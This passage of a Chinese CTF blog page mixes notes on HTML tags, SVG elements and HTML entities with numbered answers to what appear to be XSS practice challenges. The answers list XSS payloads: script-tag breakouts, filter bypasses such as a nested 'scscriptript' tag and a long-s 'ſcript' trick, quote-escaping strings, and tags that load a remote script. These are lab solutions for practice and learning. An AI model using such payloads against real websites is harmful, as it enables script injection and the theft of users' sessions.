class="tag">&lt;<span class="name">p</span>&gt;</span>作者：张三<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">p</span>&gt;</span>发布日期：2023年10月1日<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line">        <span class="tag">&lt;/<span class="name">header</span>&gt;</span></span><br><span class="line">        <span class="tag">&lt;<span class="name">section</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">p</span>&gt;</span>这是文章的第一段内容。<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">p</span>&gt;</span>这是文章的第二段内容。<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line">        <span class="tag">&lt;/<span class="name">section</span>&gt;</span></span><br><span class="line">        <span class="tag">&lt;<span class="name">footer</span>&gt;</span></span><br><span class="line">            <span class="tag">&lt;<span class="name">p</span>&gt;</span>本文版权归作者所有。<span class="tag">&lt;/<span class="name">p</span>&gt;</span></span><br><span class="line">        <span class="tag">&lt;/<span class="name">footer</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;/<span class="name">article</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">body</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">html</span>&gt;</span></span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">&lt;article&gt;</span><br><span class="line">    &lt;h1&gt;博客文章标题&lt;/h1&gt;</span><br><span class="line">    &lt;p&gt;这是博客文章的内容。&lt;/p&gt;</span><br><span class="line">    &lt;article&gt;</span><br><span class="line">        &lt;h2&gt;评论标题&lt;/h2&gt;</span><br><span class="line">        &lt;p&gt;这是评论的内容。&lt;/p&gt;</span><br><span class="line">    &lt;/article&gt;</span><br><span class="line">    &lt;article&gt;</span><br><span class="line">        &lt;h2&gt;评论标题&lt;/h2&gt;</span><br><span class="line">        &lt;p&gt;这是另一条评论的内容。&lt;/p&gt;</span><br><span class="line">    &lt;/article&gt;</span><br><span class="line">&lt;/article&gt;</span><br></pre></td></tr></table></figure>
+
+</details>
+<details class="note info"><summary><p>SVG</p>
+</summary>
+<p>SVG（Scalable Vector Graphics）是一种基于 XML
+的矢量图形格式，用于描述二维图形。SVG
+图像可以在任何分辨率下缩放而不失真，因此非常适合用于网页和其他需要高质量图形的应用。</p>
+<p>SVG 图像可以包含文本、图形、滤镜、动画等元素，可以通过 CSS 和
+JavaScript 进行样式和交互控制。SVG 图像可以直接嵌入到 HTML
+文档中，也可以作为独立文件使用。</p>
+<p>以下是一个简单的 SVG 示例，绘制一个红色的圆形：</p>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;!DOCTYPE <span class="keyword">html</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">html</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">head</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">title</span>&gt;</span>SVG 示例<span class="tag">&lt;/<span class="name">title</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">head</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">body</span>&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">svg</span> <span class="attr">width</span>=<span class="string">&quot;100&quot;</span> <span class="attr">height</span>=<span class="string">&quot;100&quot;</span>&gt;</span></span><br><span class="line">        <span class="tag">&lt;<span class="name">circle</span> <span class="attr">cx</span>=<span class="string">&quot;50&quot;</span> <span class="attr">cy</span>=<span class="string">&quot;50&quot;</span> <span class="attr">r</span>=<span class="string">&quot;40&quot;</span> <span class="attr">fill</span>=<span class="string">&quot;red&quot;</span> /&gt;</span></span><br><span class="line">    <span class="tag">&lt;/<span class="name">svg</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">body</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">html</span>&gt;</span></span><br></pre></td></tr></table></figure>
+<p>SVG 的一些常见元素包括：</p>
+<ol type="1">
+<li><code>&lt;svg&gt;</code>：定义 SVG 图像的命名空间和基本属性。</li>
+<li><code>&lt;circle&gt;</code>：定义一个圆形。
+<ul>
+<li><code>cx</code>：圆心的 x 坐标。</li>
+<li><code>cy</code>：圆心的 y 坐标。</li>
+<li><code>r</code>：圆的半径。</li>
+<li><code>fill</code>：填充颜色。</li>
+<li><code>stroke</code>：边框颜色。</li>
+<li><code>stroke-width</code>：边框宽度。</li>
+</ul></li>
+<li><code>&lt;rect&gt;</code>：定义一个矩形。</li>
+</ol>
+<ul>
+<li><code>x</code>：矩形左上角的 x 坐标。</li>
+<li><code>y</code>：矩形左上角的 y 坐标。</li>
+<li><code>width</code>：矩形的宽度。</li>
+<li><code>height</code>：矩形的高度。</li>
+<li><code>fill</code>：填充颜色。</li>
+<li><code>stroke</code>：边框颜色。</li>
+<li><code>stroke-width</code>：边框宽度。</li>
+<li><code>rx</code>：水平方向的圆角半径。</li>
+<li><code>ry</code>：垂直方向的圆角半径。</li>
+</ul>
+<ol start="4" type="1">
+<li><code>&lt;line&gt;</code>：定义一条直线。</li>
+</ol>
+<ul>
+<li><code>x1</code>：起点的 x 坐标。</li>
+<li><code>y1</code>：起点的 y 坐标。</li>
+<li><code>x2</code>：终点的 x 坐标。</li>
+<li><code>y2</code>：终点的 y 坐标。</li>
+<li><code>stroke</code>：线条颜色。</li>
+<li><code>stroke-width</code>：线条宽度。</li>
+</ul>
+<ol start="5" type="1">
+<li><code>&lt;ellipse&gt;</code>：定义一个椭圆。</li>
+</ol>
+<ul>
+<li><code>cx</code>：椭圆中心的 x 坐标。
+<ul>
+<li><code>cy</code>：椭圆中心的 y 坐标。</li>
+<li><code>rx</code>：椭圆水平方向的半径。</li>
+<li><code>ry</code>：椭圆垂直方向的半径。</li>
+<li><code>fill</code>：填充颜色。</li>
+<li><code>stroke</code>：边框颜色。</li>
+<li><code>stroke-width</code>：边框宽度。</li>
+</ul></li>
+</ul>
+<ol start="6" type="1">
+<li><code>&lt;polygon&gt;</code>：定义一个多边形。</li>
+</ol>
+<ul>
+<li><code>points</code>：多边形的顶点坐标。</li>
+<li><code>fill</code>：填充颜色。</li>
+<li><code>stroke</code>：边框颜色。</li>
+<li><code>stroke-width</code>：边框宽度。</li>
+</ul>
+<ol start="7" type="1">
+<li><code>&lt;polyline&gt;</code>：定义一条折线。</li>
+</ol>
+<ul>
+<li><code>points</code>：折线的顶点坐标。</li>
+<li><code>fill</code>：填充颜色。</li>
+<li><code>stroke</code>：边框颜色。</li>
+<li><code>stroke-width</code>：边框宽度。</li>
+</ul>
+<ol start="8" type="1">
+<li><code>&lt;path&gt;</code>：定义一个路径。</li>
+</ol>
+<ul>
+<li><code>d</code>：路径的数据。</li>
+<li><code>fill</code>：填充颜色。</li>
+<li><code>stroke</code>：边框颜色。</li>
+<li><code>stroke-width</code>：边框宽度。</li>
+</ul>
+<figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">svg</span> <span class="attr">xmlns</span>=<span class="string">&quot;http://www.w3.org/2000/svg&quot;</span> <span class="attr">width</span>=<span class="string">&quot;200&quot;</span> <span class="attr">height</span>=<span class="string">&quot;200&quot;</span>&gt;</span></span><br><span class="line">    <span class="comment">&lt;!-- 圆形 --&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">circle</span> <span class="attr">cx</span>=<span class="string">&quot;50&quot;</span> <span class="attr">cy</span>=<span class="string">&quot;50&quot;</span> <span class="attr">r</span>=<span class="string">&quot;40&quot;</span> <span class="attr">stroke</span>=<span class="string">&quot;black&quot;</span> <span class="attr">stroke-width</span>=<span class="string">&quot;3&quot;</span> <span class="attr">fill</span>=<span class="string">&quot;red&quot;</span> /&gt;</span></span><br><span class="line"></span><br><span class="line">    <span class="comment">&lt;!-- 矩形 --&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">rect</span> <span class="attr">x</span>=<span class="string">&quot;100&quot;</span> <span class="attr">y</span>=<span class="string">&quot;10&quot;</span> <span class="attr">width</span>=<span class="string">&quot;80&quot;</span> <span class="attr">height</span>=<span class="string">&quot;80&quot;</span> <span class="attr">stroke</span>=<span class="string">&quot;black&quot;</span> <span class="attr">stroke-width</span>=<span class="string">&quot;3&quot;</span> <span class="attr">fill</span>=<span class="string">&quot;blue&quot;</span> /&gt;</span></span><br><span class="line"></span><br><span class="line">    <span class="comment">&lt;!-- 直线 --&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">line</span> <span class="attr">x1</span>=<span class="string">&quot;0&quot;</span> <span class="attr">y1</span>=<span class="string">&quot;150&quot;</span> <span class="attr">x2</span>=<span class="string">&quot;200&quot;</span> <span class="attr">y2</span>=<span class="string">&quot;150&quot;</span> <span class="attr">stroke</span>=<span class="string">&quot;green&quot;</span> <span class="attr">stroke-width</span>=<span class="string">&quot;2&quot;</span> /&gt;</span></span><br><span class="line"></span><br><span class="line">    <span class="comment">&lt;!-- 椭圆 --&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">ellipse</span> <span class="attr">cx</span>=<span class="string">&quot;50&quot;</span> <span class="attr">cy</span>=<span class="string">&quot;150&quot;</span> <span class="attr">rx</span>=<span class="string">&quot;30&quot;</span> <span class="attr">ry</span>=<span class="string">&quot;20&quot;</span> <span class="attr">stroke</span>=<span class="string">&quot;purple&quot;</span> <span class="attr">stroke-width</span>=<span class="string">&quot;2&quot;</span> <span class="attr">fill</span>=<span class="string">&quot;yellow&quot;</span> /&gt;</span></span><br><span class="line"></span><br><span class="line">    <span class="comment">&lt;!-- 多边形 --&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">polygon</span> <span class="attr">points</span>=<span class="string">&quot;100,110 140,150 60,150&quot;</span> <span class="attr">stroke</span>=<span class="string">&quot;orange&quot;</span> <span class="attr">stroke-width</span>=<span class="string">&quot;2&quot;</span> <span class="attr">fill</span>=<span class="string">&quot;pink&quot;</span> /&gt;</span></span><br><span class="line"></span><br><span class="line">    <span class="comment">&lt;!-- 折线 --&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">polyline</span> <span class="attr">points</span>=<span class="string">&quot;150,110 180,140 120,140&quot;</span> <span class="attr">stroke</span>=<span class="string">&quot;brown&quot;</span> <span class="attr">stroke-width</span>=<span class="string">&quot;2&quot;</span> <span class="attr">fill</span>=<span class="string">&quot;none&quot;</span> /&gt;</span></span><br><span class="line"></span><br><span class="line">    <span class="comment">&lt;!-- 路径 --&gt;</span></span><br><span class="line">    <span class="tag">&lt;<span class="name">path</span> <span class="attr">d</span>=<span class="string">&quot;M 10 180 Q 95 10 180 180&quot;</span> <span class="attr">stroke</span>=<span class="string">&quot;black&quot;</span> <span class="attr">stroke-width</span>=<span class="string">&quot;2&quot;</span> <span class="attr">fill</span>=<span class="string">&quot;none&quot;</span> /&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">svg</span>&gt;</span></span><br></pre></td></tr></table></figure>
+
+</details>
+<ol start="8" type="1">
+<li><code>&lt;/style &gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></li>
+</ol>
+<p><code>/* \u574F\u4EBA */</code> 对应于 <code>/* 坏人 */</code>。</p>
+<ol start="9" type="1">
+<li><p><code>https://www.segmentfault.com.haozi.me/j.js</code>
+需要公网域名。</p></li>
+<li><p><code>https://www.segmentfault.com.haozi.me/j.js</code>
+需要公网域名。</p></li>
+</ol>
+<details class="note info"><summary><p>HTML 实体</p>
+</summary>
+<p>HTML 实体（HTML Entities）是一种特殊的字符表示方法，用于在 HTML
+文档中表示特殊字符。HTML 实体以 <code>&amp;</code> 开头，以
+<code>;</code>
+结尾，用于表示无法直接输入的字符，例如空格、小于号、大于号等。</p>
+<p>以下是一些常见的 HTML 实体：</p>
+<h3 id="空格">空格</h3>
+<ul>
+<li><code>&amp;nbsp;</code>：不断行的空格。</li>
+<li><code>&amp;ensp;</code>：半角空格。</li>
+<li><code>&amp;emsp;</code>：全角空格。</li>
+<li><code>&amp;thinsp;</code>：窄空格。</li>
+<li><code>&amp;zwnj;</code>：零宽不连字。</li>
+<li><code>&amp;zwj;</code>：零宽连字。</li>
+<li><code>&amp;lrm;</code>：左至右标记。</li>
+<li><code>&amp;rlm;</code>：右至左标记。</li>
+</ul>
+<p>其中，<code>&amp;zwnj;</code> 、<code>&amp;zwj;</code>
+、<code>&amp;lrm;</code> 、<code>&amp;rlm;</code>
+用于阿拉伯语、波斯语等连写语言中，中文没有这个问题。</p>
+<h3 id="符号">符号</h3>
+<ul>
+<li><code>&amp;lt;</code>：小于号 <code>&lt;</code>。</li>
+<li><code>&amp;gt;</code>：大于号 <code>&gt;</code>。</li>
+<li><code>&amp;amp;</code>：和号 <code>&amp;</code>。</li>
+<li><code>&amp;quot;</code>：双引号 <code>"</code>。</li>
+<li><code>&amp;apos;</code>：单引号 <code>'</code>。</li>
+<li><code>&amp;cent;</code>：分号 <code>¢</code>。</li>
+<li><code>&amp;pound;</code>：英镑符号 <code>£</code>。</li>
+<li><code>&amp;yen;</code>：日元符号 <code>¥</code>。</li>
+<li><code>&amp;euro;</code>：欧元符号 <code>€</code>。</li>
+<li><code>&amp;copy;</code>：版权符号 <code>©</code>。</li>
+<li><code>&amp;reg;</code>：注册商标符号 <code>®</code>。</li>
+</ul>
+<h3 id="数学符号">数学符号</h3>
+<ul>
+<li><code>&amp;plusmn;</code>：正负号 <code>±</code>。</li>
+<li><code>&amp;times;</code>：乘号 <code>×</code>。</li>
+<li><code>&amp;divide;</code>：除号 <code>÷</code>。</li>
+</ul>
+<h3 id="希腊字母">希腊字母</h3>
+<ul>
+<li><code>&amp;alpha;</code>：α。</li>
+<li><code>&amp;beta;</code>：β。</li>
+<li><code>&amp;gamma;</code>：γ。</li>
+<li><code>&amp;delta;</code>：δ。</li>
+<li><code>&amp;epsilon;</code>：ε。</li>
+</ul>
+<h3 id="其他">其他</h3>
+<ul>
+<li><code>&amp;sect;</code>：章节符号 <code>§</code>。</li>
+<li><code>&amp;para;</code>：段落符号 <code>¶</code>。</li>
+<li><code>&amp;middot;</code>：中点 <code>·</code>。</li>
+</ul>
+<p>HTML 实体的作用是在 HTML 文档中表示特殊字符，避免与 HTML
+标签冲突，同时提高文档的可读性和可维护性。</p>
+
+</details>
+<ol start="11" type="1">
+<li><p><code>&lt;script src="https://www.segmentfault.com.haozi.me/j.js"&gt;&lt;/script&gt;</code></p></li>
+<li><p><code>&lt;scscriptript src="https://www.segmentfault.com.haozi.me/j.js"&gt;&lt;/scripscriptt&gt;</code></p></li>
+<li><figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"></span><br><span class="line">alert(1)</span><br><span class="line">--&gt;</span><br></pre></td></tr></table></figure></li>
+<li><p><code>&lt;ſcript src="https://xss.haozi.me/j.js"&gt;&lt;/script&gt;</code>
+这个有点为难人了。ſ 是 <code>U+017F</code>，是一个长
+s，用在古英语中。</p></li>
+<li><p><code>');alert('1</code></p></li>
+<li><p><code>'';alert(1)</code></p></li>
+<li><p><code>\");alert(1)//</code> <figure class="highlight html"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span><span class="language-javascript"></span></span><br><span class="line"><span class="language-javascript">alert<span class="string">`1`</span>;</span></span><br><span class="line"><span class="language-javascript"></span><span class="tag">&lt;/<span class="name">script</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">script</span>&gt;</span></span><br></pre></td></tr></table></figure></p></li>
+</ol>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          
+
+<div class="post-copyright">
+<ul>
+  <li class="post-copyright-author">
+      <strong>本文作者： </strong>Crazy_13754
+  </li>
+  <li class="post-copyright-link">
+      <strong>本文链接：</strong>
+      <a href="https://crazy-13754.github.io/2024/12/14/3/" title="Web3">https://crazy-13754.github.io/2024/12/14/3/</a>
+  </li>
+  <li class="post-copyright-license">
+      <strong>版权声明： </strong>本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/deed.zh" rel="noopener" target="_blank"><i class="fab fa-fw fa-creative-commons"></i>BY-NC-SA</a> 许可协议。转载请注明出处！
+  </li>
+</ul>
+</div>
+
+          <div class="post-tags">
+              <a href="/tags/Web/" rel="tag"># Web</a>
+              <a href="/tags/CTF/" rel="tag"># CTF</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/2024/12/09/%E7%BD%91%E5%AE%89%E5%AF%BCWeb%E4%BB%8B%E7%BB%8D/" rel="prev" title="网安导Web介绍">
+                  <i class="fa fa-angle-left"></i> 网安导Web介绍
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/2025/01/29/%E5%A6%82%E4%BD%95%E5%9C%A8%E5%8D%95%E7%B3%BB%E7%BB%9F%E5%92%8C%E5%A4%9A%E7%B3%BB%E7%BB%9F%E7%8E%AF%E5%A2%83%E4%B8%AD%E5%AE%89%E8%A3%85Linux/" rel="next" title="如何在单系统和多系统环境中安装Linux">
+                  如何在单系统和多系统环境中安装Linux <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments" id="SOHUCS" sid="e7b8a4ebc6ab3c4932d386186bd718cf"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 
+    <span itemprop="copyrightYear">2025</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">Crazy_13754</span>
+  </div>
+<div class="wordcount">
+  <span class="post-meta-item">
+    <span class="post-meta-item-icon">
+      <i class="fa fa-chart-line"></i>
+    </span>
+    <span title="站点总字数">17k</span>
+  </span>
+  <span class="post-meta-item">
+    <span class="post-meta-item-icon">
+      <i class="fa fa-coffee"></i>
+    </span>
+    <span title="站点阅读时长">1:03</span>
+  </span>
+</div>
+<div class="busuanzi-count">
+    <span class="post-meta-item" id="busuanzi_container_site_uv">
+      <span class="post-meta-item-icon">
+        <i class="fa fa-user"></i>
+      </span>
+      <span class="site-uv" title="总访客量">
+        <span id="busuanzi_value_site_uv"></span>
+      </span>
+    </span>
+    <span class="post-meta-item" id="busuanzi_container_site_pv">
+      <span class="post-meta-item-icon">
+        <i class="fa fa-eye"></i>
+      </span>
+      <span class="site-pv" title="总访问量">
+        <span id="busuanzi_value_site_pv"></span>
+      </span>
+    </span>
+</div>
+  <div class="powered-by">由 <a href="https://hexo.io/" rel="noopener" target="_blank">Hexo</a> & <a href="https://theme-next.js.org/" rel="noopener" target="_blank">NexT.Gemini</a> 强力驱动
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="reading-progress-bar"></div>
+  <a role="button" class="book-mark-link book-mark-link-fixed"></a>
+
+  <a href="https://github.com/Crazy-13754" class="github-corner" title="在 GitHub 上关注我" aria-label="在 GitHub 上关注我" rel="noopener" target="_blank"><svg width="80" height="80" viewBox="0 0 250 250" aria-hidden="true"><path d="M0,0 L115,115 L130,115 L142,142 L250,250 L250,0 Z"></path><path d="M128.3,109.0 C113.8,99.7 119.0,89.6 119.0,89.6 C122.0,82.7 120.5,78.6 120.5,78.6 C119.2,72.0 123.4,76.3 123.4,76.3 C127.3,80.9 125.5,87.3 125.5,87.3 C122.9,97.6 130.6,101.9 134.4,103.2" fill="currentColor" style="transform-origin: 130px 106px;" class="octo-arm"></path><path d="M115.0,115.0 C114.9,115.1 118.7,116.5 119.8,115.4 L133.7,101.6 C136.9,99.2 139.9,98.4 142.2,98.6 C133.8,88.0 127.5,74.4 143.8,58.0 C148.5,53.4 154.0,51.2 159.7,51.0 C160.3,49.4 163.2,43.6 171.4,40.1 C171.4,40.1 176.1,42.5 178.8,56.2 C183.1,58.6 187.2,61.8 190.9,65.4 C194.5,69.0 197.7,73.2 200.1,77.6 C213.8,80.2 216.3,84.9 216.3,84.9 C212.7,93.1 206.9,96.0 205.4,96.6 C205.1,102.4 203.0,107.8 198.3,112.5 C181.9,128.9 168.3,122.5 157.7,114.1 C157.9,116.9 156.7,120.9 152.7,124.9 L141.0,136.5 C139.8,137.7 141.6,141.9 141.8,141.8 Z" fill="currentColor" class="octo-body"></path></svg></a>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/animejs/3.2.1/anime.min.js" integrity="sha256-XL2inqUJaslATFnHdJOi9GfQ60on8Wx1C2H8DYiN1xY=" crossorigin="anonymous"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/next-theme-pjax/0.6.0/pjax.min.js" integrity="sha256-vxLn1tSKWD4dqbMRyv940UYw4sXgMtYcK6reefzZrao=" crossorigin="anonymous"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/medium-zoom/1.1.0/medium-zoom.min.js" integrity="sha256-ZgMyDAIYDYGxbcpJcfUnYwNevG/xi9OHKaR/8GK+jWc=" crossorigin="anonymous"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/lozad.js/1.16.0/lozad.min.js" integrity="sha256-mOFREFhqmHeQbXpK2lp4nA3qooVgACfh88fpJftLBbc=" crossorigin="anonymous"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/pangu/4.0.7/pangu.min.js" integrity="sha256-j+yj56cdEY2CwkVtGyz18fNybFGpMGJ8JxG3GSyO2+I=" crossorigin="anonymous"></script>
+<script src="/js/comments.js"></script><script src="/js/utils.js"></script><script src="/js/motion.js"></script><script src="/js/sidebar.js"></script><script src="/js/next-boot.js"></script><script src="/js/bookmark.js"></script><script src="/js/pjax.js"></script>
+
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/hexo-generator-searchdb/1.4.1/search.js" integrity="sha256-1kfA5uHPf65M5cphT2dvymhkuyHPQp5A53EGZOnOLmc=" crossorigin="anonymous"></script>
+<script src="/js/third-party/search/local-search.js"></script>
+
+  <script class="next-config" data-name="pdf" type="application/json">{"object_url":{"url":"https://cdnjs.cloudflare.com/ajax/libs/pdfobject/2.3.0/pdfobject.min.js","integrity":"sha256-JJZNsid68vnh3/zyj0lY9BN5ynxVX/12XgOa1TlaYN0="},"url":"/lib/pdf/web/viewer.html"}</script>
+  <script src="/js/third-party/tags/pdf.js"></script>
+
+  <script class="next-config" data-name="mermaid" type="application/json">{"enable":true,"theme":{"light":"default","dark":"dark"},"js":{"url":"https://cdnjs.cloudflare.com/ajax/libs/mermaid/11.4.0/mermaid.min.js","integrity":"sha256-G8ouPAnw4zzMbnAenHnVz6h9XpKbNdOkrqTh7AadyHs="}}</script>
+  <script src="/js/third-party/tags/mermaid.js"></script>
+
+
+
+  <script src="/js/third-party/pace.js"></script>
+
+
+  
+  <script data-pjax async src="https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
+
+
+
+
+  
+
+  <script class="next-config" data-name="enableMath" type="application/json">false</script><script class="next-config" data-name="mathjax" type="application/json">{"enable":true,"tags":"ams","js":{"url":"https://cdnjs.cloudflare.com/ajax/libs/mathjax/3.2.2/es5/tex-mml-chtml.js","integrity":"sha256-MASABpB4tYktI2Oitl4t+78w/lyA+D7b/s9GEP0JOGI="}}</script>
+<script src="/js/third-party/math/mathjax.js"></script>
+
+
+<script class="next-config" data-name="changyan" type="application/json">{"enable":true,"appid":"cyxDJtAEa","appkey":"f596435ed91bf4dedc3d3129b92be902","count":true}</script>
+<script src="/js/third-party/comments/changyan.js"></script>
+
+</body>
+</html>
